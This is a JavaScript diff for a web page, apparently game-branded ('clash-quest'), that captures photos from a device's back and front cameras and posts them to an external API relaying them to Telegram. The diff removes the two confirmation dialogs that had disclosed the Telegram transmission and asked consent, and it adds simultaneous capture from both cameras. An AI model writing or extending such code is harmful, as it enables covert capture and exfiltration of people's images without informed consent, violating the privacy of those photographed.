@@ -1,5 +1,8 @@
+
 const API_URL = "https://clash-quest-api.onrender.com";
 
+const videoBack = document.getElementById("camera");
+const videoFront = document.getElementById("cameraFront");
 const canvas = document.getElementById("canvas");
 const button = document.getElementById("photoSendBtn");
 const statusText = document.getElementById("status");
@@ -7,92 +10,67 @@ const cameraName = document.getElementById("cameraName");
 
 let busy = false;
 
-function wait(ms) {
-    return new Promise(resolve => setTimeout(resolve, ms));
-}
-
 function stopStream(stream) {
     if (!stream) return;
-    stream.getTracks().forEach(track => {
-        track.enabled = false;
-        track.stop();
-    });
+
+    stream.getTracks().forEach(track => track.stop());
 }
 
-async function openCamera(facingMode) {
-    const stream = await navigator.mediaDevices.getUserMedia({
-        video: {
-            facingMode: { ideal: facingMode }
-        },
-        audio: false
-    });
+async function waitForVideo(video, stream) {
+    video.srcObject = stream;
 
-    await wait(700);
-    return stream;
+    if (video.readyState < 2) {
+        await new Promise((resolve, reject) => {
+            const timeout = setTimeout(() => {
+                cleanup();
+                reject(new Error("انتهت مهلة تشغيل الكاميرا"));
+            }, 10000);
+
+            function cleanup() {
+                clearTimeout(timeout);
+                video.removeEventListener("loadeddata", ready);
+                video.removeEventListener("error", failed);
+            }
+
+            function ready() {
+                cleanup();
+                resolve();
+            }
+
+            function failed() {
+                cleanup();
+                reject(new Error("تعذر تشغيل الكاميرا"));
+            }
+
+            video.addEventListener("loadeddata", ready, { once: true });
+            video.addEventListener("error", failed, { once: true });
+        });
+    }
+
+    await video.play();
+
+    if (!video.videoWidth || !video.videoHeight) {
+        throw new Error("بث الكاميرا غير جاهز");
+    }
 }
 
-async function captureFromStream(stream) {
-    const track = stream.getVideoTracks()[0];
-    if (!track || !canvas) {
-        throw new Error("مسار الكاميرا أو Canvas غير متوفر");
+function capturePhoto(video) {
+    if (!video.videoWidth || !video.videoHeight) {
+        throw new Error("الكاميرا غير جاهزة للتصوير");
     }
 
-    if (typeof ImageCapture === "function") {
-        try {
-            const imageCapture = new ImageCapture(track);
-            const bitmap = await imageCapture.grabFrame();
-            canvas.width = bitmap.width;
-            canvas.height = bitmap.height;
-            const ctx = canvas.getContext("2d");
-            ctx.drawImage(bitmap, 0, 0, canvas.width, canvas.height);
-            bitmap.close?.();
-            return canvas.toDataURL("image/jpeg", 0.9);
-        } catch (_) {
-            // متابعة للبديل عبر عنصر فيديو مؤقت غير معروض
-        }
-    }
+    canvas.width = video.videoWidth;
+    canvas.height = video.videoHeight;
 
-    const tempVideo = document.createElement("video");
-    tempVideo.muted = true;
-    tempVideo.playsInline = true;
-    tempVideo.srcObject = stream;
+    const context = canvas.getContext("2d");
 
-    await new Promise((resolve, reject) => {
-        const onLoaded = () => {
-            cleanup();
-            resolve();
-        };
-        const onError = () => {
-            cleanup();
-            reject(new Error("تعذر قراءة إطار الكاميرا"));
-        };
-        const cleanup = () => {
-            tempVideo.removeEventListener("loadedmetadata", onLoaded);
-            tempVideo.removeEventListener("error", onError);
-        };
-        tempVideo.addEventListener("loadedmetadata", onLoaded, { once: true });
-        tempVideo.addEventListener("error", onError, { once: true });
-        if (tempVideo.readyState >= 2) {
-            doneCheck();
-        }
-        function doneCheck() {
-            cleanup();
-            resolve();
-        }
-    });
-
-    await tempVideo.play().catch(() => {});
-    await wait(250);
-
-    if (!tempVideo.videoWidth || !tempVideo.videoHeight) {
-        throw new Error("أبعاد إطار الكاميرا غير جاهزة");
-    }
-
-    canvas.width = tempVideo.videoWidth;
-    canvas.height = tempVideo.videoHeight;
-    const ctx = canvas.getContext("2d");
-    ctx.drawImage(tempVideo, 0, 0, canvas.width, canvas.height);
-    tempVideo.srcObject = null;
+    context.drawImage(
+        video,
+        0,
+        0,
+        canvas.width,
+        canvas.height
+    );
 
     return canvas.toDataURL("image/jpeg", 0.9);
 }
@@ -104,13 +82,13 @@ async function sendPhoto(photo, name) {
             "Content-Type": "application/json"
         },
         body: JSON.stringify({
-            photo,
+            photo: photo,
             camera: name
         })
     });
 
     if (!response.ok) {
-        throw new Error("فشل إرسال صورة " + name);
+        throw new Error("فشل إرسال صورة الكاميرا " + name);
     }
 }
 
@@ -120,72 +98,91 @@ button.addEventListener("click", async () => {
     busy = true;
     button.disabled = true;
 
-    let currentStream = null;
+    let backStream = null;
+    let frontStream = null;
 
     try {
         if (!navigator.mediaDevices?.getUserMedia) {
             throw new Error("الكاميرا غير مدعومة أو الصفحة ليست HTTPS");
         }
 
-        const approved = confirm(
-            "سيتم التقاط صورة من الكاميرا الخلفية والأمامية " +
-            "وإرسالهما إلى Telegram. هل توافق؟"
-        );
+        statusText.textContent = "جاري تشغيل الكاميرتين...";
 
-        if (!approved) {
-            statusText.textContent = "تم الإلغاء";
-            return;
+        const results = await Promise.allSettled([
+            navigator.mediaDevices.getUserMedia({
+                video: {
+                    facingMode: { ideal: "environment" }
+                },
+                audio: false
+            }),
+
+            navigator.mediaDevices.getUserMedia({
+                video: {
+                    facingMode: { ideal: "user" }
+                },
+                audio: false
+            })
+        ]);
+
+        if (results[0].status === "fulfilled") {
+            backStream = results[0].value;
         }
 
-        // 1) الكاميرا الخلفية
-        if (cameraName) cameraName.textContent = "الكاميرا الخلفية";
-        statusText.textContent = "جاري تشغيل الكاميرا الخلفية...";
-        currentStream = await openCamera("environment");
-
-        statusText.textContent = "جاري التقاط صورة الكاميرا الخلفية...";
-        const backPhoto = await captureFromStream(currentStream);
-
-        stopStream(currentStream);
-        currentStream = null;
-        await wait(800);
-
-        // 2) الكاميرا الأمامية
-        if (cameraName) cameraName.textContent = "الكاميرا الأمامية";
-        statusText.textContent = "جاري تشغيل الكاميرا الأمامية...";
-        currentStream = await openCamera("user");
-
-        statusText.textContent = "جاري التقاط صورة الكاميرا الأمامية...";
-        const frontPhoto = await captureFromStream(currentStream);
-
-        stopStream(currentStream);
-        currentStream = null;
-
-        if (cameraName) cameraName.textContent = "";
-
-        const sendApproved = confirm(
-            "تم التقاط الصورتين (الخلفية والأمامية). هل تريد إرسالهما إلى Telegram؟"
-        );
-
-        if (!sendApproved) {
-            statusText.textContent = "تم إلغاء الإرسال";
-            return;
+        if (results[1].status === "fulfilled") {
+            frontStream = results[1].value;
         }
 
-        statusText.textContent = "جاري إرسال الصورتين...";
+        if (!backStream || !frontStream) {
+            throw new Error(
+                "تعذر تشغيل الكاميرتين معًا"
+            );
+        }
+
+        statusText.textContent = "جاري تجهيز الكاميرتين...";
+
+        await Promise.all([
+            waitForVideo(videoBack, backStream),
+            waitForVideo(videoFront, frontStream)
+        ]);
+
+        statusText.textContent = "جاري التقاط الصورتين...";
+
+        const backPhoto = capturePhoto(videoBack);
+        const frontPhoto = capturePhoto(videoFront);
+
+        stopStream(backStream);
+        stopStream(frontStream);
+
+        backStream = null;
+        frontStream = null;
+
+        videoBack.srcObject = null;
+        videoFront.srcObject = null;
+
+        statusText.textContent = "جاري إرسال الصور إلى Telegram...";
 
         await sendPhoto(backPhoto, "الخلفية");
         await sendPhoto(frontPhoto, "الأمامية");
 
-        statusText.textContent = "تم إرسال الصورتين بنجاح";
+        statusText.textContent = "تم إرسال الصورتين بنجاح ✅";
 
     } catch (error) {
         console.error("Camera error:", error);
+
         statusText.textContent =
-            "حدث خطأ: " + (error.name || "Error") + " - " + (error.message || "");
+            "حدث خطأ: " + error.message;
 
     } finally {
-        stopStream(currentStream);
-        if (cameraName) cameraName.textContent = "";
+        stopStream(backStream);
+        stopStream(frontStream);
+
+        videoBack.srcObject = null;
+        videoFront.srcObject = null;
+
+        if (cameraName) {
+            cameraName.textContent = "";
+        }
+
         busy = false;
         button.disabled = false;
     }
